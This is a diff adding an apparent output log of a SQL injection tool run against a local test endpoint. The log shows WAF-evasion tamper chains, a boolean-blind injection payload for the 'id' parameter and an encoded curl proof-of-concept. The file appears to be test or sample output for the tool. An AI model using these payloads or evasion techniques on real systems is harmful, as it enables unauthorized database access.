@@ -1,0 +1,20 @@
+$ sqlex -u 'http://127.0.0.1:8000/mysql/waf?id=1' -t B -b --flush-session --auto-tamper --identify-waf --current-db
+
+[WARNING] requests are being blocked by an unidentified WAF/IPS (block page pattern: (?i)(access|request)\s+(is\s+)?(denied|blocked|forbidden|rejected))
+[INFO] auto-tamper enabled: space2comment -> randomcase -> between -> charencode
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 02718=2718
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/waf?id=1%2f%2a%2a%2f%41%4e%64%2f%2a%2a%2f%30%32%37%31%38%3d%32%37%31%38'
+
+[THROTTLE] 3 consecutive blocked responses (HTTP 403) — backing off to 2s; consider --tamper or --stealth
+[INFO] current database: ''
+
+[STATS] 30 requests in 18.2s | 10 blocked
+
+[exit=0] [wall=18.2s]
